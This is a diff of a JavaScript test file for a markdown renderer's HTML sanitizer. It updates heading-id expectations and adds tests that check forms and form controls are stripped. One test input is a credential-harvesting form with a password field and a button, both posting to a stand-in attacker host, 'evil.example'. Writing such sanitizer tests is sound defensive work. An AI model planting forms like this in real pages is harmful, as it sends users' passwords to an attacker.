@@ -46,7 +46,7 @@ describe('renderMarkdown', () => {
 
   it('adds GitHub-style heading ids', async () => {
     const html = await renderMarkdown('## Kurulum Adımları');
-    expect(html).toContain('id="kurulum-adımları"');
+    expect(html).toContain('id="user-content-kurulum-adımları"');
   });
 
   it('shows YAML front matter as a muted code block', async () => {
@@ -90,5 +90,25 @@ describe('math', () => {
     expect(d.querySelector('.katex')).not.toBeNull();
     expect(d.querySelector('.katex-display')).not.toBeNull();
     expect(m.isMathLoaded()).toBe(true);
+  });
+});
+
+describe('review fixes', () => {
+  it('removes forms and form controls but keeps task checkboxes', async () => {
+    const html = await renderMarkdown(
+      '<form action="https://evil.example/x"><input name=pw type=password><button formaction="https://evil.example">Go</button><select></select><textarea></textarea></form>\n\n- [ ] task\n',
+    );
+    expect(html).not.toContain('<form');
+    expect(html).not.toContain('<button');
+    expect(html).not.toContain('<select');
+    expect(html).not.toContain('<textarea');
+    expect(html).not.toContain('formaction');
+    expect(dom(html).querySelector('input[type=checkbox]')).not.toBeNull();
+  });
+
+  it('keeps ids for headings that clash with document properties', async () => {
+    const html = await renderMarkdown('## Scripts\n\n## Images\n');
+    expect(html).toContain('id="user-content-scripts"');
+    expect(html).toContain('id="user-content-images"');
   });
 });
